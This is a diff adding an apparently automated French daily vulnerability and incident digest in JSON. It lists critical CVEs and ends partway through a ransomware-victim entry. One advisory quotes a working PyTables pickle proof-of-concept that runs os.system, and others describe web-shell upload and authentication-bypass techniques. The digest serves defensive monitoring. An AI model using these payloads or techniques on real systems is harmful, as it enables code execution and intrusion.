@@ -1,0 +1,1197 @@
+{
+  "id": "daily-2026-12-01",
+  "type": "daily",
+  "date": "2026-12-01",
+  "title": "Rapport quotidien - mardi 1 décembre 2026",
+  "summary": "Sur les dernières 24 heures, la veille recense 29 vulnérabilités critiques, 69 incidents ou compromissions et 33 signaux de fond. Acteurs et produits les plus exposés : nukeviet/nukeviet (composer), Microsoft et Android.",
+  "generatedAt": "2026-12-01T05:01:24.387Z",
+  "sections": [
+    {
+      "id": "vulns",
+      "items": [
+        {
+          "title": "CVE-2026-134019 — PyTables: Remote code execution via auto-unpickled HDF5 attributes",
+          "cve": "CVE-2026-134019",
+          "severity": "critical",
+          "score": 74,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-134019 affectant tables (pip) (score CVSS 9.8).\n\nPyTables: Remote code execution via auto-unpickled HDF5 attributes\n\ntables (PyTables) . pandas.read_hdf() builds on PyTables and reads node attributes, widening reach. v3.12 keeps automatic unpickling enabled by default for compatibility; see the workaround below.\n\nUntil v3.12 there was no opt-out.",
+          "detail": "Vulnérabilité critique CVE-2026-134019 affectant tables (pip) (score CVSS 9.8).\n\nPyTables: Remote code execution via auto-unpickled HDF5 attributes\n\ntables (PyTables) . pandas.read_hdf() builds on PyTables and reads node attributes, widening reach. v3.12 keeps automatic unpickling enabled by default for compatibility; see the workaround below.\n\nUntil v3.12 there was no opt-out. v3.12 adds allow_pickle=False / ALLOW_PICKLE = False , but automatic unpickling remains enabled by default.\n\nimport sys , os , tables class Exploit : def __reduce__ ( self ): return ( os . system , ( \"touch \" + sys . argv [ 1 ],)) f = tables . open_file ( \"malicious.h5\" , mode = \"w\" ) f . root . _v_attrs . description = Exploit () # pickled into an HDF5 attribute f . close () victim.py (stock PyTables; opens the untrusted file and reads one attribute):\n\nimport tables f = tables . open_file ( \"malicious.h5\" , mode = \"r\" ) desc = f . root . _v_attrs . description # triggers pickle.loads() f . close () Run:\n\nOpening or reading an untrusted .h5 file (a routine operation, for example in data pipelines, ML services, notebooks, or via pandas.read_hdf ) results in arbitrary code execution.\n\nv3.12 still unpickles automatically by default. For untrusted files, disable it per file:",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": "https://github.githubassets.com/assets/advisory-database-show-f32c8207dfb2.png",
+          "sources": [
+            {
+              "url": "https://github.com/advisories/GHSA-3r7g-mq96-7hhc",
+              "label": "GitHub Advisory"
+            }
+          ],
+          "url": "https://github.com/advisories/GHSA-3r7g-mq96-7hhc",
+          "pubDate": "2026-11-30T21:47:58.000Z"
+        },
+        {
+          "title": "CVE-2026-137182 — Tinyauth: Nginx authentication bypass via spoofed X-Original-URL header",
+          "cve": "CVE-2026-137182",
+          "severity": "critical",
+          "score": 72,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-137182 affectant github.com/tinyauthapp/tinyauth (go) (score CVSS 9.1).\n\nTinyauth: Nginx authentication bypass via spoofed X-Original-URL header\n\nTinyauth's Nginx forward-auth endpoint trusts the client-supplied X-Original-URL header when determining which application's access controls to enforce. This allows an attacker to bypass authentication by referencing another application's public path or bypass application-specific access restrictions by referencing an application they are authorized to access.\n\nInstances using Tinyaut…",
+          "detail": "Vulnérabilité critique CVE-2026-137182 affectant github.com/tinyauthapp/tinyauth (go) (score CVSS 9.1).\n\nTinyauth: Nginx authentication bypass via spoofed X-Original-URL header\n\nTinyauth's Nginx forward-auth endpoint trusts the client-supplied X-Original-URL header when determining which application's access controls to enforce. This allows an attacker to bypass authentication by referencing another application's public path or bypass application-specific access restrictions by referencing an application they are authorized to access.\n\nInstances using Tinyauth's /api/auth/nginx endpoint with Nginx or Nginx Proxy Manager configurations that do not explicitly overwrite or remove the X-Original-URL header. Both unauthenticated users and authenticated users with restricted application access may exploit this vulnerability.\n\nAdministrators should configure Nginx to remove the client-supplied X-Original-URL header before forwarding authorization requests to Tinyauth.\n\nAdd the following directive inside the Nginx location handling Tinyauth authentication requests:\n\nproxy_set_header X-Original-URL \"\" ; Ensure that the reverse proxy continues to supply the correct X-Forwarded-Host , X-Forwarded-Proto , and X-Forwarded-Uri headers. This mitigation applies to configurations using these forwarded headers rather than those that require a proxy-generated X-Original-URL .\n\nsteveiliop56 published to tinyauthapp/tinyauth Sep 7, 2026 Published to the GitHub Advisory Database Nov 30, 2026 Reviewed Nov 30, 2026 Last updated Nov 30, 2026 Severity Critical 9.1 CVSS overall score This score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS). / 10 CVSS v3 base metrics Attack vector Network Attack complexity Low Privileges requi",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": "https://github.githubassets.com/assets/advisory-database-show-f32c8207dfb2.png",
+          "sources": [
+            {
+              "url": "https://github.com/advisories/GHSA-vx8c-f5hh-c8pf",
+              "label": "GitHub Advisory"
+            }
+          ],
+          "url": "https://github.com/advisories/GHSA-vx8c-f5hh-c8pf",
+          "pubDate": "2026-11-30T18:03:20.000Z"
+        },
+        {
+          "title": "Hackers Offer Bundles of Alleged WordPress Plugin Zero-Days on Underground Markets",
+          "cve": null,
+          "severity": "critical",
+          "score": 61,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique affectant Microsoft.\n\nWordPress appeared in 15% of the zero-day ads recorded between January and October 2026. Only Microsoft ranked higher, with 32% of listings. Nearly all of the WordPress ads targeted third-party plugins, and only one targeted the core platform.",
+          "detail": "Vulnérabilité critique affectant Microsoft.\n\nWordPress appeared in 15% of the zero-day ads recorded between January and October 2026. Only Microsoft ranked higher, with 32% of listings. Nearly all of the WordPress ads targeted third-party plugins, and only one targeted the core platform. Sellers bundled exploits in volume: one ad offered five vulnerabilities in the LiteSpeed Cache plugin, and another [&#8230;] The post Hackers Offer Bundles of Alleged WordPress Plugin Zero-Days on Underground Markets appeared first on GBHackers Security | #1 Globally Trusted Cyber Security News Platform .",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://gbhackers.com/wordpress-zero-days/",
+              "label": "GBHackers"
+            }
+          ],
+          "url": "https://gbhackers.com/wordpress-zero-days/",
+          "pubDate": "2026-11-30T12:01:27.000Z"
+        },
+        {
+          "title": "CVE-2026-140040 — A vulnerability was detected in WAVLINK WL-WN530BE1-A M30BE1_V251117. The affected element…",
+          "cve": "CVE-2026-140040",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-140040 (score CVSS 9.9).\n\nA vulnerability was detected in WAVLINK WL-WN530BE1-A M30BE1_V251117. The affected element is the function port_forward of the file /protocol.csp of the component ioos. Performing a manipulation of the argument Name results in os command injection. Remote exploitation of the attack is possible. The exploit is now public and may be used. The vendor was contacted early about this disclosure but did not respond in any way.",
+          "detail": "Vulnérabilité critique CVE-2026-140040 (score CVSS 9.9).\n\nA vulnerability was detected in WAVLINK WL-WN530BE1-A M30BE1_V251117. The affected element is the function port_forward of the file /protocol.csp of the component ioos. Performing a manipulation of the argument Name results in os command injection. Remote exploitation of the attack is possible. The exploit is now public and may be used. The vendor was contacted early about this disclosure but did not respond in any way.\n\nScore CVSS : 9.9\n\nType de faiblesse (CWE) : CWE-77, CWE-78",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140040",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-140040/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140040",
+          "pubDate": "2026-12-01T04:17:20.420Z"
+        },
+        {
+          "title": "CVE-2026-140094 — A flaw was found in openshift-apiserver. Incomplete authorization checks in the TemplateIn…",
+          "cve": "CVE-2026-140094",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-140094 (score CVSS 9.9).\n\nA flaw was found in openshift-apiserver. Incomplete authorization checks in the TemplateInstance instantiation mechanism allow requests to specify arbitrary group memberships without proper validation. An authenticated attacker with standard template creation permissions (such as the default self-provisioner role) can exploit this flaw by submitting a TemplateInstance request containing forged administrative groups (e.g., system:cluster-admins).",
+          "detail": "Vulnérabilité critique CVE-2026-140094 (score CVSS 9.9).\n\nA flaw was found in openshift-apiserver. Incomplete authorization checks in the TemplateInstance instantiation mechanism allow requests to specify arbitrary group memberships without proper validation. An authenticated attacker with standard template creation permissions (such as the default self-provisioner role) can exploit this flaw by submitting a TemplateInstance request containing forged administrative groups (e.g., system:cluster-admins). Because the openshift-controller-manager trusts these unvalidated groups when processing the request, the attacker can cause the system to perform actions with elevated rights. This flaw allows an attacker to achieve privilege escalation, potentially gaining full administrative control over the cluster.\n\nScore CVSS : 9.9\n\nType de faiblesse (CWE) : CWE-842",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140094",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-140094/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140094",
+          "pubDate": "2026-12-01T02:18:04.507Z"
+        },
+        {
+          "title": "CVE-2026-108122 — A flaw was found in FreeIPA. When NT hash generation is disabled, the `ipaNTHash` attribut…",
+          "cve": "CVE-2026-108122",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-108122 (score CVSS 9.8).\n\nA flaw was found in FreeIPA. When NT hash generation is disabled, the `ipaNTHash` attribute written on the next password change is a predictable all-zero value instead of being left unset. FreeIPA's Samba passdb backend accepts this value without validating its contents, allowing a remote attacker who knows a valid username to authenticate as that user via Samba NTLM pass-the-hash, without a password.",
+          "detail": "Vulnérabilité critique CVE-2026-108122 (score CVSS 9.8).\n\nA flaw was found in FreeIPA. When NT hash generation is disabled, the `ipaNTHash` attribute written on the next password change is a predictable all-zero value instead of being left unset. FreeIPA's Samba passdb backend accepts this value without validating its contents, allowing a remote attacker who knows a valid username to authenticate as that user via Samba NTLM pass-the-hash, without a password. On servers configured for Active Directory trust, this can allow impersonation of privileged accounts and unauthorized access to, or modification of, cross-forest trust configuration.\n\nScore CVSS : 9.8\n\nType de faiblesse (CWE) : CWE-798",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-108122",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-108122/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-108122",
+          "pubDate": "2026-11-30T23:17:22.700Z"
+        },
+        {
+          "title": "CVE-2023-54425 — Kedacom Phoenix surveillance platform streaming media server through 1R2SP8Fix5L contains …",
+          "cve": "CVE-2023-54425",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2023-54425 (score CVSS 9.8).\n\nKedacom Phoenix surveillance platform streaming media server through 1R2SP8Fix5L contains an unrestricted file upload vulnerability in the /pmc-bin/upload_fcgi endpoint that allows unauthenticated attackers to write arbitrary files outside the intended upload directory.",
+          "detail": "Vulnérabilité critique CVE-2023-54425 (score CVSS 9.8).\n\nKedacom Phoenix surveillance platform streaming media server through 1R2SP8Fix5L contains an unrestricted file upload vulnerability in the /pmc-bin/upload_fcgi endpoint that allows unauthenticated attackers to write arbitrary files outside the intended upload directory. Attackers can send a multipart POST request with path traversal sequences in the uploadDir parameter and an arbitrary uploadName, such as a .php file with an image Content-Type, to place a web shell in the web root and execute arbitrary code on the server. Exploitation evidence was first observed by the Shadowserver Foundation on 2025-01-20.\n\nScore CVSS : 9.8\n\nType de faiblesse (CWE) : CWE-22",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2023-54425",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2023-54425/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2023-54425",
+          "pubDate": "2026-11-30T19:17:42.600Z"
+        },
+        {
+          "title": "CVE-2026-138670 — A weakness has been identified in TOTOLINK X6000R up to 9.4.0cu.1458_B20250708. The impact…",
+          "cve": "CVE-2026-138670",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-138670 (score CVSS 9.8).\n\nA weakness has been identified in TOTOLINK X6000R up to 9.4.0cu.1458_B20250708. The impacted element is the function setStaticDhcpRules/arp_bind of the file /usr/sbin/shttpd. Executing a manipulation of the argument ip can lead to authentication bypass using alternate channel. The attack can be launched remotely.",
+          "detail": "Vulnérabilité critique CVE-2026-138670 (score CVSS 9.8).\n\nA weakness has been identified in TOTOLINK X6000R up to 9.4.0cu.1458_B20250708. The impacted element is the function setStaticDhcpRules/arp_bind of the file /usr/sbin/shttpd. Executing a manipulation of the argument ip can lead to authentication bypass using alternate channel. The attack can be launched remotely.\n\nScore CVSS : 9.8\n\nType de faiblesse (CWE) : CWE-287, CWE-288",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-138670",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-138670/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-138670",
+          "pubDate": "2026-11-30T18:18:56.440Z"
+        },
+        {
+          "title": "CVE-2026-137903 — Improper neutralization of special elements used in an SQL command ('SQL injection') vulne…",
+          "cve": "CVE-2026-137903",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-137903 (score CVSS 9.8).\n\nImproper neutralization of special elements used in an SQL command ('SQL injection') vulnerability in Yirmibeş Yazılım ve Danışmanlık MY ERP allows SQL Injection. This issue affects MY ERP: before 1.204.",
+          "detail": "Vulnérabilité critique CVE-2026-137903 (score CVSS 9.8).\n\nImproper neutralization of special elements used in an SQL command ('SQL injection') vulnerability in Yirmibeş Yazılım ve Danışmanlık MY ERP allows SQL Injection.\n\nThis issue affects MY ERP: before 1.204.\n\nScore CVSS : 9.8\n\nType de faiblesse (CWE) : CWE-89",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-137903",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-137903/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-137903",
+          "pubDate": "2026-11-30T14:17:31.367Z"
+        },
+        {
+          "title": "CVE-2026-138407 — A vulnerability has been found in Beetel 777VR1 Broadband Router 01.00.09/01.00.09_55. Thi…",
+          "cve": "CVE-2026-138407",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-138407 (score CVSS 10).\n\nA vulnerability has been found in Beetel 777VR1 Broadband Router 01.00.09/01.00.09_55. This issue affects some unknown processing of the component Router Management Console. The manipulation leads to improper authentication. It is possible to initiate the attack remotely. The exploit has been disclosed to the public and may be used. The vendor was contacted early about this disclosure but did not respond in any way.",
+          "detail": "Vulnérabilité critique CVE-2026-138407 (score CVSS 10).\n\nA vulnerability has been found in Beetel 777VR1 Broadband Router 01.00.09/01.00.09_55. This issue affects some unknown processing of the component Router Management Console. The manipulation leads to improper authentication. It is possible to initiate the attack remotely. The exploit has been disclosed to the public and may be used. The vendor was contacted early about this disclosure but did not respond in any way.\n\nScore CVSS : 10\n\nType de faiblesse (CWE) : CWE-287",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-138407",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-138407/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-138407",
+          "pubDate": "2026-11-30T09:17:23.320Z"
+        },
+        {
+          "title": "CVE-2026-127148 — The CmpChannelMgr and CmpChannelMgrEmbedded components of the CODESYS Control runtime syst…",
+          "cve": "CVE-2026-127148",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-127148 (score CVSS 9.8).\n\nThe CmpChannelMgr and CmpChannelMgrEmbedded components of the CODESYS Control runtime system performs improper length checking when handling online service packets, resulting in an out-of-bounds write. By sending a specially crafted packet, an unauthenticated remote attacker can exploit this flaw to execute arbitrary code on the affected product.",
+          "detail": "Vulnérabilité critique CVE-2026-127148 (score CVSS 9.8).\n\nThe CmpChannelMgr and CmpChannelMgrEmbedded components of the CODESYS Control runtime system performs improper length checking when handling online service packets, resulting in an out-of-bounds write. By sending a specially crafted packet, an unauthenticated remote attacker can exploit this flaw to execute arbitrary code on the affected product.\n\nScore CVSS : 9.8\n\nType de faiblesse (CWE) : CWE-787",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-127148",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-127148/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-127148",
+          "pubDate": "2026-11-30T09:17:19.433Z"
+        },
+        {
+          "title": "CVE-2026-138391 — A vulnerability has been found in D-Link DI-8100 16.07.26A1. Affected by this issue is the…",
+          "cve": "CVE-2026-138391",
+          "severity": "critical",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-138391 (score CVSS 10).\n\nA vulnerability has been found in D-Link DI-8100 16.07.26A1. Affected by this issue is the function httpd_do_recv of the file /usr/sbin/jhttpd. The manipulation leads to heap-based buffer overflow. The attack may be initiated remotely. The exploit has been disclosed to the public and may be used.",
+          "detail": "Vulnérabilité critique CVE-2026-138391 (score CVSS 10).\n\nA vulnerability has been found in D-Link DI-8100 16.07.26A1. Affected by this issue is the function httpd_do_recv of the file /usr/sbin/jhttpd. The manipulation leads to heap-based buffer overflow. The attack may be initiated remotely. The exploit has been disclosed to the public and may be used.\n\nScore CVSS : 10\n\nType de faiblesse (CWE) : CWE-119, CWE-122",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-138391",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-138391/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-138391",
+          "pubDate": "2026-11-30T06:17:25.487Z"
+        },
+        {
+          "title": "CVE-2026-94597 — NukeViet CMS: Remote Code Execution via image-upload bypass chain (PHP short-tag detection bypass + double-extension filename)",
+          "cve": "CVE-2026-94597",
+          "severity": "high",
+          "score": 58,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité élevée CVE-2026-94597 affectant nukeviet/nukeviet (composer) (score CVSS 7.5).\n\nNukeViet CMS: Remote Code Execution via image-upload bypass chain (PHP short-tag detection bypass + double-extension filename)\n\nAn attacker uploads a valid image (for example a GIF) with PHP code appended after the image data - a polyglot - and passes every upload check by chaining four weaknesses:\n\nOn servers configured with short_open_tag = On and Apache mod_php using AddHandler application/x-httpd-php .php , the uploaded file is executed as PHP.",
+          "detail": "Vulnérabilité élevée CVE-2026-94597 affectant nukeviet/nukeviet (composer) (score CVSS 7.5).\n\nNukeViet CMS: Remote Code Execution via image-upload bypass chain (PHP short-tag detection bypass + double-extension filename)\n\nAn attacker uploads a valid image (for example a GIF) with PHP code appended after the image data - a polyglot - and passes every upload check by chaining four weaknesses:\n\nOn servers configured with short_open_tag = On and Apache mod_php using AddHandler application/x-httpd-php .php , the uploaded file is executed as PHP. This yields arbitrary OS command execution as the web-server user (for example www-data ): full site compromise, disclosure of database credentials, arbitrary file read/write, and pivoting into the internal network or the cloud metadata service.\n\nYes. The issue is fixed in the next release (commit 570307107 ). The fix hardens the upload pipeline at the application layer, so protection no longer depends on the web-server configuration:\n\nThese are mitigations only - the robust fix is to upgrade, because the underlying weakness is in the upload-validation and filename logic, not in the web-server configuration.\n\nhoaquynhtim99 published to nukeviet/nukeviet Oct 2, 2026 Published by the National Vulnerability Database Nov 20, 2026 Published to the GitHub Advisory Database Nov 30, 2026 Reviewed Nov 30, 2026 Last updated Nov 30, 2026 Severity High 7.5 CVSS overall score This score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS). / 10 CVSS v3 base metrics Attack vector Network Attack complexity High Privileges required Low User interaction None Scope Unchanged Confidentiality High Integrity High Availability High Learn more about base metrics CVSS v3 base metrics Attack ve",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": "https://github.githubassets.com/assets/advisory-database-show-f32c8207dfb2.png",
+          "sources": [
+            {
+              "url": "https://github.com/advisories/GHSA-2cvj-x8hg-6wcq",
+              "label": "GitHub Advisory"
+            }
+          ],
+          "url": "https://github.com/advisories/GHSA-2cvj-x8hg-6wcq",
+          "pubDate": "2026-11-30T21:05:01.000Z"
+        },
+        {
+          "title": "CVE-2026-61832 — NukeViet CMS: PHP Object Injection to RCE in extension store via unverified HTTP response",
+          "cve": "CVE-2026-61832",
+          "severity": "high",
+          "score": 58,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité élevée CVE-2026-61832 affectant nukeviet/nukeviet (composer) (score CVSS 7.5).\n\nNukeViet CMS: PHP Object Injection to RCE in extension store via unverified HTTP response\n\nThe extension/store management handlers deserialize an HTTP response body with an unrestricted unserialize() (no allowed_classes restriction), while the bundled HTTP client disables TLS certificate verification by default.",
+          "detail": "Vulnérabilité élevée CVE-2026-61832 affectant nukeviet/nukeviet (composer) (score CVSS 7.5).\n\nNukeViet CMS: PHP Object Injection to RCE in extension store via unverified HTTP response\n\nThe extension/store management handlers deserialize an HTTP response body with an unrestricted unserialize() (no allowed_classes restriction), while the bundled HTTP client disables TLS certificate verification by default. Because the certificate of the remote endpoint is not validated, a network / man-in-the-middle (MITM) attacker positioned on the path to the store endpoint (e.g. via DNS spoofing, a hostile/shared network, or a compromised resolver/upstream) can substitute the response body with an attacker-chosen PHP serialized payload.\n\nWho is impacted: NukeViet 4.x installations. Exploitation requires two preconditions: (1) an attacker able to intercept/alter the server's outbound traffic to the store endpoint, and (2) a privileged administrator (GODADMIN) performing a routine store action (opening the store list, install, update, or detail). The attacker does not need an account on the target.\n\nYes. The issue is fixed by two complementary hardening measures:\n\nUsers should upgrade to the patched release (NukeViet 4.6.xx or later — replace with the exact fixed version/tag).\n\nhoaquynhtim99 published to nukeviet/nukeviet Jul 15, 2026 Published by the National Vulnerability Database Nov 20, 2026 Published to the GitHub Advisory Database Nov 30, 2026 Reviewed Nov 30, 2026 Severity High 7.5 CVSS overall score This score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS). / 10 CVSS v3 base metrics Attack vector Network Attack complexity High Privileges required None User interaction Required Scope Unchanged Confidentiality H",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": "https://github.githubassets.com/assets/advisory-database-show-f32c8207dfb2.png",
+          "sources": [
+            {
+              "url": "https://github.com/advisories/GHSA-9xfw-vx6g-wpmm",
+              "label": "GitHub Advisory"
+            }
+          ],
+          "url": "https://github.com/advisories/GHSA-9xfw-vx6g-wpmm",
+          "pubDate": "2026-11-30T19:55:15.000Z"
+        },
+        {
+          "title": "CVE-2026-90958 — A flaw was found in FreeIPA. When AD-trust/SMB support is enabled, SMB/NTLM authentication…",
+          "cve": "CVE-2026-90958",
+          "severity": "critical",
+          "score": 57,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Vulnérabilité critique CVE-2026-90958 (score CVSS 9.1).\n\nA flaw was found in FreeIPA. When AD-trust/SMB support is enabled, SMB/NTLM authentication does not increment the account-lockout failure counter used by Kerberos authentication, allowing an attacker to make unlimited password-guessing attempts against an account over SMB without triggering the configured lockout policy.",
+          "detail": "Vulnérabilité critique CVE-2026-90958 (score CVSS 9.1).\n\nA flaw was found in FreeIPA. When AD-trust/SMB support is enabled, SMB/NTLM authentication does not increment the account-lockout failure counter used by Kerberos authentication, allowing an attacker to make unlimited password-guessing attempts against an account over SMB without triggering the configured lockout policy.\n\nScore CVSS : 9.1\n\nType de faiblesse (CWE) : CWE-307",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-90958",
+              "label": "NVD"
+            },
+            {
+              "url": "https://www.cvedetails.com/cve/CVE-2026-90958/",
+              "label": "CVE Details"
+            }
+          ],
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-90958",
+          "pubDate": "2026-11-30T23:17:27.523Z"
+        },
+        {
+          "title": "Bulletin d'actualité CERTFR-2026-ACT-050 (30 novembre 2026)",
+          "cve": null,
+          "severity": "culture",
+          "score": 12,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Vulnérabilité élevée.\n\nCe bulletin d'actualité du CERT-FR revient sur les vulnérabilités significatives de la semaine passée pour souligner leurs criticités. Il ne remplace pas l'analyse de l'ensemble des avis et alertes publiés par le CERT-FR dans le cadre d'une analyse de risques pour prioriser l'application des... Voir en ligne : https://www.cert.cyber.gouv.fr/actu...",
+          "detail": "Vulnérabilité élevée.\n\nCe bulletin d'actualité du CERT-FR revient sur les vulnérabilités significatives de la semaine passée pour souligner leurs criticités. Il ne remplace pas l'analyse de l'ensemble des avis et alertes publiés par le CERT-FR dans le cadre d'une analyse de risques pour prioriser l'application des... Voir en ligne : https://www.cert.cyber.gouv.fr/actu...",
+          "action": "Vérifier l'exposition du parc et appliquer le correctif éditeur dès sa disponibilité.",
+          "image": null,
+          "sources": [
+            {
+              "url": "https://www.globalsecuritymag.fr/bulletin-d-actualite-certfr-2026-act-050-30-novembre-2026.html",
+              "label": "Global Sec Mag"
+            }
+          ],
+          "url": "https://www.globalsecuritymag.fr/bulletin-d-actualite-certfr-2026-act-050-30-novembre-2026.html",
+          "pubDate": "2026-12-01T05:01:08.463Z"
+        }
+      ]
+    },
+    {
+      "id": "attacks",
+      "items": [
+        {
+          "title": "Porter Engigoneering — rançongiciel incransom (Canada)",
+          "cve": null,
+          "severity": "news",
+          "score": 89,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par ransomware.live.\n\nVictime revendiquée par le groupe de rançongiciel incransom. Pays : Canada. Secteur : Manufacturing. # Porter Engineering Limited **Industry:** Sawmill Scanning, Optimization & Process Control Systems **Headquarters:** Richmond, British Columbia, Canada **Founded:** 1971 **Ownership:** Employee-Owned (Private) **Revenue:** CAD $14.7 Million (FY2025) **Employees:** 39 --- ## Summary Porter Engineering Limited is a Canadian industrial technology firm special…",
+          "detail": "Incident de sécurité rapporté par ransomware.live.\n\nVictime revendiquée par le groupe de rançongiciel incransom.\n\nPays : Canada.\n\nSecteur : Manufacturing.\n\n# Porter Engineering Limited\r\n\r\n**Industry:** Sawmill Scanning, Optimization & Process Control Systems\r\n**Headquarters:** Richmond, British Columbia, Canada\r\n**Founded:** 1971\r\n**Ownership:** Employee-Owned (Private)\r\n**Revenue:** CAD $14.7 Million (FY2025)\r\n**Employees:** 39\r\n\r\n---\r\n\r\n## Summary\r\n\r\nPorter Engineering Limited is a Canadian industrial technology firm specializing in real-time sawmill scanning, optimization, and process control systems. Founded in 1971 by Dr. Andy Porter, the company designs, manufactures, and services log merchandisers, canters, profilers, and curve saw optimization systems deployed across **44 major sawmill operations** in Canada and the United States. The company operates from Richmond, BC and maintains active remote access into client mill control networks.\r\n\r\nA comprehensive breach of Porter Engineering's infrastructure has resulted in the exfiltration of **1,529,864 files totaling 1.0 TB** of data — encompassing the company's complete email archive, file servers, ERP system, and SQL databases. The breach extends beyond Porter's own corporate data: **active VPN credentials, network maps, and PLC source code for dozens of client sawmill facilities** are included in the compromised materials.\r\n\r\nAttempts to engage Porter Engineering's management regarding this matter have not resulted in a resolution.\r\n\r\n---\r\n\r\n## Scope of Compromised Data\r\n\r\n**Total volume:** 1,529,864 files\r\n**Data size:** 1.0 TB\r\n**Servers compromised:** OAK (NetApp file server), HORSERADISH2 (SQL Server legacy), HORSERADISH3 (SYSPRO 8 ERP), MDaemon mail server\r\n**Coverage:** 2006–2026 (20 years of corporate records)\r\n\r\n### 